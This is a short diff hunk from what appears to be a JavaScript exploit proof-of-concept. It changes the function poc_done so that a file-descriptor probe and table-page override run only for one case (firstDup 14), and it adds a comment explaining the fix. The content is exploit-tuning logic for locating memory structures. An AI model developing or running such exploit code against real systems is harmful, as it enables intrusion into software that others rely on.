@@ -1338,7 +1338,10 @@ function poc_done() {
     let note = 'no-exploit';
     let tb = p756FindTablePage(c2, q);
     let basePath = 0;
-    if (useC2 && c2.cap16k.length > 0) {
+    // The sb=8+14*0x30 / cands:[14] override is firstDup=14-specific; at firstDup=17 it
+    // forces a wrong fd14 probe and replaces the correct tb. Gate it to firstDup===14 so
+    // fd17 falls through to the (non-fd14) p756FindTablePage result. (TailNotLocated/mistral)
+    if (useC2 && c2.cap16k.length > 0 && q.firstDup === 14) {
       const bp = c2.cap16k[0];
       const sb = 8 + 14 * 0x30;
       const fp0 = p756U64(c2.b, bp * P756_SZ + sb);
